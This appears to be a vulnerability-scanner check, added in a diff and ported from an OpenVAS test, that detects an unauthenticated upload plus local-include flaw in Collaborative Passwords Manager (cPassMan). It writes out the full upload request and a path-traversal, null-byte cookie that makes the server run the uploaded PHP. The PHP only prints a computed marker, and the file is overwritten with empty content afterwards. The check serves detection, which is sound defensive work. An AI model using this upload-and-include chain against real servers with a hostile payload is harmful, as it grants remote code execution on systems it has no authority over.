@@ -1,0 +1,117 @@
+# Collaborative Passwords Manager (cPassMan) — unauthenticated file upload + local include = PHP code execution
+#
+# includes/libraries/uploadify/uploadify.php accepts an upload without a login and stores it under a name
+# derived from the file name (its md5); index.php then includes the file named by the user_language cookie,
+# so a cookie of ../../../<md5 of the name>%00 runs the uploaded content as PHP.
+#
+# Detection (QoD 97, intrusive: one small file is uploaded, then overwritten by an empty one): under
+# /cpassman and the web root, POST a multipart upload to <dir>/includes/libraries/uploadify/uploadify.php with
+# a random file name and the content <?php print "NOCTIS".(A*B); die; ?> (A, B random); it must answer 200.
+# Then GET <dir>/index.php with the cookie user_language=../../../<md5(file name)>%00 must return NOCTIS<A*B>.
+# Only a server that runs the uploaded file computes the product.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_cpassman_47379.nasl (GPL-2.0-only); same requests (the tail of
+# the source is truncated in the backlog issue: the cleanup, which uploads an empty content under the same
+# name, is reproduced from the visible structure). Deviation (benign proof): the NASL runs phpinfo(); this
+# feed prints a computed marker.
+uid: f3e588c8-e9f4-4881-aade-0981bae2537a
+name: "cPassMan uploadify.php unauthenticated upload and PHP code execution"
+description: |
+  The uploadify.php script of Collaborative Passwords Manager (cPassMan) accepts file uploads without any
+  login, and index.php includes the file named by the user_language cookie, so an uploaded PHP file can be
+  made to run.
+
+  This check uploads a small PHP file whose output is the product of two random numbers, loads index.php with
+  the cookie that points at it, and reports the issue when the page holds the product, which only a server
+  running the uploaded file can compute. The uploaded file is then overwritten with empty content.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [cpassman, file-upload, lfi, rce, php, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_cpassman_47379.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/47379"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let file = "noctis" + rand_hex(6);
+      let boundary = "---------------------------4827543632391";
+      let part = |content| "--" + boundary + "\r\nContent-Disposition: form-data; name=\"Filedata\"; filename=\"" + file + "\";\r\nContent-Type: text/plain\r\n\r\n" + content + "\r\n--" + boundary + "--\r\n";
+      let code = "<?php print \"NOCTIS\".(" + a + "*" + b + "); die; ?>";
+      let up = part.call(code);
+      let clean = part.call("");
+      #{ want: "NOCTIS" + (a * b), md5: md5(file), boundary: boundary,
+         up_req: "Content-Length: " + up.len() + "\r\n\r\n" + up,
+         clean_req: "Content-Length: " + clean.len() + "\r\n\r\n" + clean }
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/cpassman", ""]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {connected: false, banner: ""}
+
+  - id: upload
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/includes/libraries/uploadify/uploadify.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{sc.up_req}}"
+    timeout_secs: 10
+    store_as: up
+
+  - id: uploaded
+    action: script
+    store_as: u
+    code: |
+      #{ ok: up.connected && type_of(up.banner) == "string" && ereg("^HTTP/1\\.[01] 200", up.banner) }
+
+  - id: run-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php HTTP/1.1\r\nHost: {{target_host}}\r\nCookie: user_language=../../../{{sc.md5}}%00\r\nConnection: close\r\nContent-Length: 0\r\n\r\n"
+    timeout_secs: 10
+    condition: "u.ok"
+    store_as: run
+
+  - id: cleanup
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/includes/libraries/uploadify/uploadify.php HTTP/1.1\r\nHost: {{target_host}}\r\nContent-Type: multipart/form-data; boundary={{sc.boundary}}\r\nConnection: close\r\n{{sc.clean_req}}"
+    timeout_secs: 10
+    condition: "u.ok"
+    store_as: cleaned
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: u.ok && run.connected && type_of(run.banner) == "string" && stridx(run.banner, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "cPassMan uploadify.php unauthenticated upload and PHP code execution"
+        description: "A file uploaded to uploadify.php without any login was run by index.php through the user_language cookie, and the page returned the product of two random numbers computed by the server: arbitrary PHP can be uploaded and run. The uploaded test file was overwritten with empty content afterwards."
+        remediation: "Upgrade Collaborative Passwords Manager to a release that requires authentication for uploads and validates the user_language cookie, and remove leftover files from the upload directory."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/includes/libraries/uploadify/uploadify.php stored an upload, and GET {{dir}}/index.php with user_language=../../../{{sc.md5}}%00 returned {{sc.want}}"
+      stop: true
